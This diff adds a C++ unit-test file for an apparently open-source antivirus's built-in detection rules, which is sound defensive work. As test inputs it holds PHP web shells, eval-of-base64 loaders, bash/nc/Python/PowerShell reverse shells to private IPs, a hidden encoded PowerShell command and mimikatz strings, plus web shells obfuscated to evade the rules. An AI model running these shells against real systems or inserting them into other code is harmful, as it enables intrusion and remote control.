@@ -1,0 +1,186 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+#include "ice/builtin_rules.h"
+
+#include "ice/rule_set.h"
+
+#include <gtest/gtest.h>
+
+#include <cstdint>
+#include <filesystem>
+#include <fstream>
+#include <iterator>
+#include <string>
+#include <vector>
+
+namespace {
+
+using Names = std::vector<std::string>;
+
+// Puts a sample together from two halves. In one piece, this file or the test
+// program could look like malware to another antivirus.
+std::string join(const std::string& first, const std::string& second)
+{
+    return first + second;
+}
+
+// Every letter with a zero behind it, as Windows stores text in many places.
+std::string wide(const std::string& text)
+{
+    std::string result;
+    for (const char c : text) {
+        result += c;
+        result += '\0';
+    }
+    return result;
+}
+
+class BuiltinRules : public testing::Test {
+protected:
+    // The names of the rules that match a text.
+    Names matches(const std::string& text)
+    {
+        scan_.start();
+        scan_.add(std::vector<std::uint8_t>(text.begin(), text.end()));
+        Names names;
+        for (const ice::Rule* const rule : scan_.finish()) {
+            names.push_back(rule->name);
+        }
+        return names;
+    }
+
+    ice::RuleSet rules_{ice::builtin_rules()};
+    ice::RuleScan scan_{rules_};
+};
+
+TEST_F(BuiltinRules, FindTheEicarTestFile)
+{
+    const std::string eicar =
+        join("X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-", "ANTIVIRUS-TEST-FILE!$H+H*");
+
+    EXPECT_EQ(matches(eicar), Names{"eicar_test_file"});
+    EXPECT_EQ(matches(eicar + " \r\n"), Names{"eicar_test_file"});
+    // The standard says that these two don't count.
+    EXPECT_EQ(matches("text: " + eicar), Names{});
+    EXPECT_EQ(matches(eicar + std::string(61, ' ')), Names{});
+}
+
+TEST_F(BuiltinRules, FindPhpWebShells)
+{
+    for (const std::string& code : {
+             join("<?php sys", "tem($_GET['cmd']); ?>"),
+             join("<?php echo shell_ex", "ec($_REQUEST[\"c\"]); ?>"),
+             join("<?php @ev", "al($_POST['password']); ?>"),
+             join("<?php Pass", "Thru($_COOKIE['x']); ?>"),
+             join("<?=`$_G", "ET[0]`?>"),
+             join("# Write-up\n\nUpload this file:\n\n```php\n<?php sys",
+                  "tem($_GET['c']); ?>\n```"),
+         }) {
+        EXPECT_EQ(matches(code), Names{"php_web_shell"}) << code;
+    }
+
+    EXPECT_EQ(matches("<?php system('ls -l'); $page = $_GET['page']; echo $_POST['name']; ?>"),
+              Names{});
+    EXPECT_EQ(matches("Never give $_GET to system(). Use escapeshellarg() first."), Names{});
+}
+
+TEST_F(BuiltinRules, FindPhpThatTakesACommandFromAWebPage)
+{
+    const std::string code =
+        join("<?php if (isset($_REQUEST['cmd'])) { $cmd = ($_REQUEST['cmd']); ",
+             "system($cmd); die; } ?>");
+
+    EXPECT_EQ(matches(code), Names{"php_command_from_web_page"});
+
+    // Far apart in a large program, both parts say little.
+    EXPECT_EQ(matches(code + std::string(21'000, ' ')), Names{});
+    EXPECT_EQ(matches("<?php if ($_GET['cmd'] == 'list') { exec('ls', $files); } ?>"), Names{});
+}
+
+TEST_F(BuiltinRules, FindHiddenPhpCode)
+{
+    EXPECT_EQ(matches(join("<?php ev", "al(base64_decode('aGVsbG8=')); ?>")),
+              Names{"php_hidden_code"});
+    EXPECT_EQ(matches(join("<?php ev", "al(gzinflate(base64_decode($x))); ?>")),
+              Names{"php_hidden_code"});
+
+    EXPECT_EQ(matches("<?php file_put_contents('a.png', base64_decode($image)); ?>"), Names{});
+}
+
+TEST_F(BuiltinRules, FindPhpReverseShells)
+{
+    EXPECT_EQ(matches(join("$shell = '/bin/sh -", "i'; $sock = fsockopen($ip, $port); "
+                                                  "$process = proc_open($shell, $io, $pipes);")),
+              Names{"php_reverse_shell"});
+    EXPECT_EQ(matches(join("$sock=fsockopen(\"10.0.0.1\",1234);", "exec(\"sh <&3 >&3 2>&3\");")),
+              Names{"php_reverse_shell"});
+
+    EXPECT_EQ(
+        matches("$mail = fsockopen('mail.example.com', 25); proc_open('php job.php', [], $p);"),
+        Names{});
+}
+
+TEST_F(BuiltinRules, FindReverseShells)
+{
+    for (const std::string& command : {
+             join("bash -i >& /dev/", "tcp/10.10.14.2/4444 0>&1"),
+             join("rm /tmp/f;mkfifo /tmp/f;",
+                  "cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.2 4444 >/tmp/f"),
+             join("nc -e /bin", "/bash 10.10.14.2 4444"),
+             join("s.connect((\"10.0.0.1\",1234));os.dup2(",
+                  "s.fileno(),0); os.dup2(s.fileno(),1)"),
+             join("$sendback = (iex $data", " 2>&1 | Out-String );"),
+         }) {
+        EXPECT_EQ(matches(command), Names{"reverse_shell"}) << command;
+    }
+
+    EXPECT_EQ(matches("bash -c 'cat < /dev/tcp/localhost/80'; nc -l 8080; nc -e none"), Names{});
+    EXPECT_EQ(matches("os.dup2(log.fileno(), 1)"), Names{});
+}
+
+TEST_F(BuiltinRules, FindHiddenPowerShellCommands)
+{
+    const std::string command = join("powershell.exe -nop -w hid", "den -enc JABjAGwAaQBlAG4AdAA=");
+
+    EXPECT_EQ(matches(command), Names{"powershell_hidden_command"});
+    EXPECT_EQ(matches("shortcut " + wide(command)), Names{"powershell_hidden_command"});
+
+    EXPECT_EQ(matches("powershell -NoProfile -ExecutionPolicy Bypass -File build.ps1"), Names{});
+}
+
+TEST_F(BuiltinRules, FindMimikatz)
+{
+    const std::string texts =
+        wide(join("mimi", "katz")) + wide(join("sekur", "lsa")) + "gentilkiwi";
+
+    EXPECT_EQ(matches("MZ" + texts), Names{"mimikatz"});
+
+    // A write-up about it is only a text.
+    EXPECT_EQ(matches("How to use " + texts), Names{});
+}
+
+// The weakness of rules, and the reason for stage 3: they only see what is there
+// in plain text. All of these still work as a web shell.
+TEST_F(BuiltinRules, MissDisguisedCode)
+{
+    EXPECT_EQ(matches("<?php ('sys'.'tem')($_GET['cmd']); ?>"), Names{});
+    EXPECT_EQ(matches("<?php $f = 'sys'.'tem'; $f($_GET['cmd']); ?>"), Names{});
+    EXPECT_EQ(matches(join("<?php sys", "tem /* hello */ ($_GET['cmd']); ?>")), Names{});
+}
+
+// An antivirus that reports its own files would be embarrassing.
+TEST_F(BuiltinRules, DoNotMatchTheirOwnFiles)
+{
+    int files = 0;
+    for (const auto& entry : std::filesystem::directory_iterator(ICE_RULES_FOLDER)) {
+        if (entry.is_regular_file()) {
+            std::ifstream file(entry.path(), std::ios::binary);
+            const std::string text{std::istreambuf_iterator<char>(file),
+                                   std::istreambuf_iterator<char>()};
+            EXPECT_EQ(matches(text), Names{}) << entry.path();
+            ++files;
+        }
+    }
+    EXPECT_GE(files, 5);
+}
+
+} // namespace
